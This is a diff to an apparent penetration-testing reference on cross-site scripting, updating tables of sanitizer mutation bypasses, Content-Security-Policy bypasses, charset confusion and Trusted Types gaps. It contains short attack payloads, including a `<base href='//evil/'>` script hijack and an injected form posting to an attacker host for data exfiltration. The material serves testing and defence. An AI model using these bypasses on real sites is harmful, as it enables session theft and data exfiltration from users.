@@ -36,12 +36,13 @@ The reliable modern route is **mutation XSS**: the browser mutates sanitizer-app
 | Defeats | Technique |
 |---|---|
 | DOMPurify nesting depth checks | deeply nested markup (CVE-2024-47875 / -45801 class) |
-| `SAFE_FOR_TEMPLATES` | template-literal `${}` survives (CVE-2025-26791, < 3.2.4) |
+| `SAFE_FOR_TEMPLATES` | template-literal `${}` survives (CVE-2025-26791, < 3.2.4); nested `<form>` reparse rejoins split braces when output is compiled by a template engine (CVE-2026-144292, < 3.5.0) |
 | foreign-content handling | SVG/MathML namespace confusion (`<math><mtext>…<style>…<img onerror>`) |
 | raw-text element handling | `<style>`/`<xmp>` relocated into a foreign context reparses |
-| multiple libs (JS/PHP/Java/.NET) | HyperText Mischief Language `<template>`-streaming + processing-instruction route (2025) |
+| multiple libs (JS/PHP/Java/.NET) | HyperText Mischief Language `<template>`-streaming + processing-instruction route (Heyes, 2026-12) |
 | older builds | comment confusion `<!--><script>…</script>-->` |
-| native Sanitizer API | Firefox `setHTML()`/Sanitizer API parser quirks still mutate |
+| native Sanitizer API | the 2022 Firefox bypass targeted the old pre-standard API (historical); test the standard `setHTML()` (Firefox 148, Chromium) on its own merits |
+| CSS allowed, script stripped | CSS exfiltration / hotwiring / CSSOM mutation (Heyes, "CSS: the bomb inside your inbox", 2026-08) |
 
 Workflow: fingerprint version → map to CVE → pick the matching mutation shape → confirm → report "upgrade to current". See `arsenal.md` §9 for payloads.
 
@@ -55,13 +56,14 @@ Read the policy first (`Content-Security-Policy` header or `<meta http-equiv>`),
 
 | Policy weakness | Bypass |
 |---|---|
-| `object-src` not set | `<object data="javascript:…">` / `<embed>` |
+| `object-src` not set | plugin-era route (historical since Flash EOL 2020); `<object>`/`<embed>` with `javascript:` is unreliable today |
+| `form-action` not set | it does not fall back to `default-src`: injected `<form action=//you>` exfiltrates without script ("Blind trust", 2026-11) |
 | `base-uri` not set + relative scripts | `<base href="//evil/">` hijacks relative `<script src>` |
 | Allowlisted host serves **JSONP** | `<script src="https://allowed/jsonp?callback=alert//">` |
 | Allowlisted host serves a **framework** (Angular/Vue) + `unsafe-eval` | CSTI/framework gadget runs as trusted code |
 | `strict-dynamic` | inject into an **already-trusted** script's input → trust propagates to child scripts |
 | `unsafe-eval` present | `Function()`/`setTimeout(str)`/template gadgets |
-| Nonce **reused** across responses or **predictable** | copy/guess the nonce into your `<script nonce=…>` |
+| Nonce **reused** across responses (cached HTML, static nonce) or **predictable** | copy/guess the nonce into your `<script nonce=…>`; read it from the raw response, since browsers hide nonce attributes from DOM/CSS reads |
 | Nonce/base/loader config read from the DOM | **DOM-clobber** that config (see §4) |
 | `unsafe-inline` present (no nonce) | plain inline `<script>` / `on*=` |
 | Policy only in `report-only` mode | not enforced — inline runs; reports expose the sink |
@@ -94,7 +96,7 @@ Tooling: DOM Invader (Burp), DOMino (DEF CON 33) for automated gadget discovery 
 
 ## 5. HTTP / protocol-layer tricks
 
-- **Charset confusion:** no `charset` on the response + injected `<meta charset>` → UTF-7/other decoding resurrects stripped `<`.
+- **Charset confusion:** no `charset` on the response → the browser may auto-detect. UTF-7 is historical (current browsers no longer decode it); the current route is ISO-2022-JP escape sequences that switch decoding mid-document and break the context a sanitizer assumed (Sonar, "Encoding differentials: why charset matters", 2024-07). Fix: always send `charset=utf-8`.
 - **Content-type sniffing:** force a text response to render as HTML (missing `X-Content-Type-Options: nosniff`).
 - **Parameter pollution:** split the payload across duplicate params so the WAF inspects one and the app concatenates both.
 - **Reflected in error/redirect:** inject into values echoed by 400/404/30x pages the WAF inspects less.
@@ -107,8 +109,9 @@ Tooling: DOM Invader (Burp), DOMino (DEF CON 33) for automated gadget discovery 
 `require-trusted-types-for 'script'` structurally blocks most DOM-XSS sinks — but:
 - a **default policy** that passes input through unchanged re-opens every sink;
 - **report-only** mode enforces nothing;
-- sinks not covered by TT (e.g. some `javascript:` URL navigations) still fire.
-Check for a permissive default policy and report-only deployment.
+- sinks not covered by TT (e.g. some `javascript:` URL navigations) still fire;
+- server-rendered HTML injection is out of TT's scope entirely.
+Check for a permissive default policy and report-only deployment. Trusted Types are Baseline (Chrome, Firefox 148, Safari 26) since early 2026, so enforcement now applies in all major engines. DOM Invader v3 reports a "Defences" verdict per sink from the frame's CSP and Trusted Types.
 
 ---
 
